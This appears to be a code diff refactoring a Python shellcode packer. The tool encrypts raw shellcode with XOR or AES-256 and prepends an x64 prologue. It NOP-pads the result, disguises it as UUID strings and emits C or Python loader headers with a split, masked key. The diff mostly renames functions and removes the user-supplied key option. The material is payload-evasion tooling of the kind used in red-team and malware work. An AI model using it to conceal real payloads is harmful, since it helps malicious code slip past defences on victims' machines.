@@ -30,6 +30,7 @@ from pathlib import Path
 BYTES_PER_LINE = 16
 
 ALGORITHMS = ("xor", "aes256")
+MODES = ("c", "python", "raw")
 OBFUSCATIONS = ("uuid",)
 
 ALGORITHM_LABELS = {
@@ -46,7 +47,6 @@ TOOLCHAIN_HINT = (
 UUID_STRING_RE = (
     r'"([0-9A-F]{8}-[0-9A-F]{4}-[0-9A-F]{4}-[0-9A-F]{4}-[0-9A-F]{12})"'
 )
-
 
 # ------------------------------------------------------------------ validation
 
@@ -116,7 +116,7 @@ def xor_encrypt(data: bytes, key: bytes) -> bytes:
     return bytes(byte ^ key_byte for byte, key_byte in zip(data, cycle(key)))
 
 
-def pkcs7_pad(data: bytes, block: int = 16) -> bytes:
+def _pkcs7_pad(data: bytes, block: int = 16) -> bytes:
     """Pads data to a multiple of block with PKCS#7 padding."""
     n = block - len(data) % block
     return data + bytes([n]) * n
@@ -135,7 +135,7 @@ def aes256_cbc_encrypt(data: bytes, key: bytes, iv: bytes) -> bytes:
     """
     from Crypto.Cipher import AES  # lazy: xor-only users need no pycryptodome
 
-    return AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(data))
+    return AES.new(key, AES.MODE_CBC, iv).encrypt(_pkcs7_pad(data))
 
 
 def generate_key(nbytes: int = 32) -> bytes:
@@ -153,7 +153,7 @@ def generate_key(nbytes: int = 32) -> bytes:
     return secrets.token_bytes(nbytes)
 
 
-def xor_split(key: bytes) -> tuple[bytes, bytes]:
+def _xor_split(key: bytes) -> tuple[bytes, bytes]:
     """Splits a key into two XOR halves for the split-baked header layout.
 
     The second half is emitted pre-masked: ``key_rdata = k2 ^ k1``. The loader
@@ -179,7 +179,7 @@ def xor_split(key: bytes) -> tuple[bytes, bytes]:
 
 # ----------------------------------------------------------------- obfuscation
 
-def pack_uuid(block: bytes) -> str:
+def _pack_uuid(block: bytes) -> str:
     """Packs one 16-byte block as a UUID string (devkit byte order, uppercase).
 
     Groups: b3b2b1b0 | b5b4 | b7b6 | b8b9 | b10..b15 — exactly what
@@ -194,7 +194,7 @@ def pack_uuid(block: bytes) -> str:
     )
 
 
-def unpack_uuid(uuid: str) -> bytes:
+def _unpack_uuid(uuid: str) -> bytes:
     """Inverse of pack_uuid."""
     raw = uuid.replace("-", "")
     block = bytes.fromhex(raw)
@@ -203,7 +203,7 @@ def unpack_uuid(uuid: str) -> bytes:
                   block[8], block[9]]) + block[10:16]
 
 
-def _pack_uuid_blocks(ciphertext: bytes) -> tuple[list[str], int]:
+def pack_uuid_blocks(ciphertext: bytes) -> tuple[list[str], int]:
     """NOP-pads ciphertext to a 16-byte multiple and packs it as UUID strings.
 
     The padding uses 0x90 (NOP) — not zeros, which would be the destructive
@@ -216,13 +216,13 @@ def _pack_uuid_blocks(ciphertext: bytes) -> tuple[list[str], int]:
     padded = ciphertext
     if len(padded) % 16:
         padded += b"\x90" * (16 - len(padded) % 16)
-    uuids = [pack_uuid(padded[j:j + 16]) for j in range(0, len(padded), 16)]
+    uuids = [_pack_uuid(padded[j:j + 16]) for j in range(0, len(padded), 16)]
     return uuids, len(uuids)
 
 
 # -------------------------------------------------------------------- prologue
 
-def assemble_source(source: str) -> bytes:
+def _assemble_source(source: str) -> bytes:
     """Assembles x64 .S source text into raw binary via the mingw ucrt toolchain.
 
     Both the assembler and objcopy run inside a temporary directory; no
@@ -257,7 +257,7 @@ def assemble_source(source: str) -> bytes:
         return (tmpdir / "sc_prologue.bin").read_bytes()
 
 
-def load_prologue(prologue: Path | None) -> bytes:
+def _load_prologue(prologue: Path | None) -> bytes:
     """Loads prologue bytes from Path or None.
 
     Content-based heuristic for Path inputs: a file containing a NUL byte or
@@ -296,7 +296,7 @@ def load_prologue(prologue: Path | None) -> bytes:
             except UnicodeDecodeError:
                 data = raw  # non-UTF-8 binary stub
             else:
-                data = assemble_source(text)
+                data = _assemble_source(text)
     else:
         raise ValueError(
             "prologue must be None or a Path (.S text file or assembled .bin); "
@@ -314,13 +314,13 @@ _ENCRYPT_DISPATCH = {
 }
 
 _OBFUSCATE_DISPATCH = {
-    "uuid": _pack_uuid_blocks,
+    "uuid": pack_uuid_blocks,
 }
 
 
 @dataclass
 class PayloadResult:
-    """Everything one build produced; input to every emitter and to verify_header."""
+    """Everything one build produced; input to every emitter and to _verify_header."""
     input_name: str
     input_sha256: str
     algorithm: str
@@ -328,10 +328,9 @@ class PayloadResult:
     prologue: bytes
     plaintext: bytes          # prologue + shellcode (exact, pre-encryption)
     ciphertext: bytes         # exact, pre-padding
-    key: bytes                # full key for both algorithms (aes256; xor per-build)
+    key: bytes                # full key, minted per build; both algorithms
     key_text: bytes           # aes256 first half; b"" for xor
     key_rdata: bytes          # aes256 second half, pre-masked k2 ^ k1; b"" for xor
-    sc_key: bytes             # xor key (same object as key); b"" for aes256
     iv: bytes                 # aes256 IV; b"" for xor
     uuids: list[str]          # packed UUID strings; empty when obfuscate is None
     uuid_count: int
@@ -341,20 +340,19 @@ class PayloadResult:
         return len(self.prologue)
 
 
-def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
+def build_payload(shellcode: Path, algorithm: str,
                   prologue: Path | None = None,
                   obfuscate: str | None = None) -> PayloadResult:
     """Encrypts (and optionally obfuscates) one shellcode payload.
 
     Validates the input, loads the prologue (prepended before encryption),
     encrypts with the selected algorithm, and applies obfuscation when asked.
+    The key is ALWAYS minted per build via generate_key(32) — never accepted
+    as an input.
 
     Args:
         shellcode: Path to the raw shellcode file (must exist, be a file, be non-empty).
         algorithm: One of ALGORITHMS; no default — always explicit.
-        key: Both algorithms — None mints a per-build key via generate_key(32).
-            A supplied xor key must be non-empty; a supplied aes256 key must be
-            exactly 32 bytes.
         prologue: None or Path to a .S text / assembled .bin file.
         obfuscate: None or one of OBFUSCATIONS.
 
@@ -362,7 +360,7 @@ def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
         PayloadResult: The full build result.
 
     Raises:
-        ValueError: On any invalid input, algorithm, obfuscation, key, or prologue.
+        ValueError: On any invalid input, algorithm, obfuscation, or prologue.
     """
     if algorithm not in ALGORITHMS:
         raise ValueError(f"Unknown algorithm '{algorithm}' (choose from {', '.join(ALGORITHMS)})")
@@ -371,26 +369,17 @@ def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
     shellcode = validate_input_path(shellcode)
     shellcode_bytes = shellcode.read_bytes()
 
-    prologue_bytes = load_prologue(prologue)
+    prologue_bytes = _load_prologue(prologue)
     plaintext = prologue_bytes + shellcode_bytes
 
+    key = generate_key(32)
     if algorithm == "xor":
-        if key is None:
-            key = generate_key(32)
-        elif len(key) == 0:
-            raise ValueError("Supplied xor key must be non-empty")
         ciphertext = _ENCRYPT_DISPATCH[algorithm](plaintext, key, b"")
         key_text = key_rdata = iv = b""
-        sc_key = key
     else:  # aes256
-        if key is None:
-            key = generate_key(32)
-        elif len(key) != 32:
-            raise ValueError(f"aes256 key must be exactly 32 bytes, got {len(key)}")
         iv = generate_key(16)
         ciphertext = _ENCRYPT_DISPATCH[algorithm](plaintext, key, iv)
-        key_text, key_rdata = xor_split(key)
-        sc_key = b""
+        key_text, key_rdata = _xor_split(key)
 
     uuids: list[str] = []
     uuid_count = 0
@@ -408,7 +397,6 @@ def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
         key=key,
         key_text=key_text,
         key_rdata=key_rdata,
-        sc_key=sc_key,
         iv=iv,
         uuids=uuids,
         uuid_count=uuid_count,
@@ -482,7 +470,7 @@ def emit_c_header(result: PayloadResult) -> str:
         chunks.append(_format_c_array("key_rdata", result.key_rdata, decl="const unsigned char"))
         chunks.append(_format_c_array("sc_iv", result.iv))
     else:
-        chunks.append(_format_c_array("sc_key", result.sc_key))
+        chunks.append(_format_c_array("sc_key", result.key))
 
     if result.prologue:
         chunks.append(f"#define SC_PROLOGUE_LEN {len(result.prologue)}")
@@ -504,8 +492,8 @@ def emit_python_module(result: PayloadResult) -> str:
         arrays = [("KEY_TEXT", result.key_text), ("KEY_RDATA", result.key_rdata),
                   ("SC_IV", result.iv)]
     else:
-        arrays = [("KEY", result.sc_key)]
-    arrays.append(("PAYLOAD", result.ciphertext))
+        arrays = [("SC_KEY", result.key)]
+    arrays.append(("SC_PAYLOAD", result.ciphertext))
     for name, data in arrays:
         lines.append(f"{name} = bytes(")
         for i in range(0, len(data), BYTES_PER_LINE):
@@ -570,7 +558,7 @@ def _aes_decrypt(data: bytes, key: bytes, iv: bytes) -> bytes:
     return AES.new(key, AES.MODE_CBC, iv).decrypt(data)
 
 
-def verify_header(header_text: str, result: PayloadResult) -> None:
+def _verify_header(header_text: str, result: PayloadResult) -> None:
     """Parse-based roundtrip check of an emitted C header against a PayloadResult.
 
     Recombines the key FROM THE EMITTED HALVES (aes) or reads sc_key (xor),
@@ -591,7 +579,7 @@ def verify_header(header_text: str, result: PayloadResult) -> None:
             raise ValueError("UUID count mismatch between strings and SC_UUID_COUNT")
         if expected != result.uuid_count:
             raise ValueError("SC_UUID_COUNT mismatch against built payload")
-        ciphertext = b"".join(unpack_uuid(u) for u in uuids)
+        ciphertext = b"".join(_unpack_uuid(u) for u in uuids)
         if result.algorithm == "xor":
             m_len = re.search(r"#define SC_PAYLOAD_LEN (\d+)", header_text)
             if not m_len or int(m_len.group(1)) != len(result.ciphertext):
@@ -633,7 +621,7 @@ def verify_header(header_text: str, result: PayloadResult) -> None:
 # --------------------------------------------------------------- orchestration
 
 def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
-                 key: bytes | None = None, prologue: Path | None = None,
+                 prologue: Path | None = None,
                  obfuscate: str | None = None) -> PayloadResult:
     """One-call pipeline: build -> emit -> (C mode) verify -> atomic write.
 
@@ -648,7 +636,6 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
         mode: One of 'c', 'python', 'raw'.
         out_path: Destination file path (must differ from the shellcode path).
         algorithm: One of ALGORITHMS.
-        key: See build_payload.
         prologue: See build_payload (Path or None).
         obfuscate: One of OBFUSCATIONS; C mode only.
 
@@ -659,8 +646,8 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
         ValueError: On invalid mode/obfuscation combination, identical input and
             output paths, or any build/emission/verification failure.
     """
-    if mode not in ("c", "python", "raw"):
-        raise ValueError(f"Unknown mode '{mode}' (choose from 'c', 'python', 'raw')")
+    if mode not in MODES:
+        raise ValueError(f"Unknown mode '{mode}' (choose from {', '.join(MODES)}")
     if obfuscate is not None and mode != "c":
         raise ValueError("obfuscation applies to C mode only")
     shellcode = Path(shellcode)
@@ -668,7 +655,7 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
     if shellcode.resolve() == out_path.resolve():
         raise ValueError("Input and output paths cannot be the same file.")
 
-    result = build_payload(shellcode, algorithm, key=key, prologue=prologue,
+    result = build_payload(shellcode, algorithm, prologue=prologue,
                            obfuscate=obfuscate)
 
     if mode == "c":
@@ -676,7 +663,7 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
         tmp = out_path.with_name(out_path.name + ".tmp")
         tmp.write_text(header_text)
         try:
-            verify_header(header_text, result)
+            _verify_header(header_text, result)
         except ValueError:
             tmp.unlink(missing_ok=True)
             raise
@@ -750,7 +737,7 @@ def setup_argparse() -> argparse.Namespace:
     parser.add_argument(
         "-m",
         "--mode",
-        choices=["c", "python", "raw"],
+        choices=list(MODES),
         required=True,
         metavar="MODE",
         help="Output mode (c header, python module or raw bytes)",
@@ -799,22 +786,16 @@ def main():
 
 
 __all__ = [
+    "PayloadResult",
     "build_payload",
     "emit_payload",
-    "PayloadResult",
     "emit_c_header",
     "emit_python_module",
     "emit_raw",
-    "verify_header",
+    "generate_key",
     "xor_encrypt",
     "aes256_cbc_encrypt",
-    "generate_key",
-    "xor_split",
-    "pack_uuid",
-    "unpack_uuid",
-    "assemble_source",
-    "load_prologue",
-    "pkcs7_pad",
+    "MODES",
     "ALGORITHMS",
     "OBFUSCATIONS",
 ]
